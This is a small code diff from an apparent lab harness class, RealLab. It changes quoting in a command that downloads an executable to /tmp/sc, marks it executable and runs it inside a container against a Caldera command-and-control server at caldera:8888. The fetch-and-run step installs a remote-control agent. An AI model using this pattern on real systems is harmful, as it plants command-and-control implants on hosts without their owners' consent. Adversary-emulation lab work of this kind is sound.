@@ -359,7 +359,7 @@ class RealLab:
             "open('/tmp/sc','wb').write(u.urlopen(r).read())"
         )
         run = (
-            f"python3 -c \"{download}\" && chmod +x /tmp/sc && "
+            f'python3 -c "{download}" && chmod +x /tmp/sc && '
             f"/tmp/sc -server http://caldera:8888 -group {group} -v > /tmp/sc.log 2>&1"
         )
         self.compose("exec", "-d", "-T", target, "sh", "-c", run)
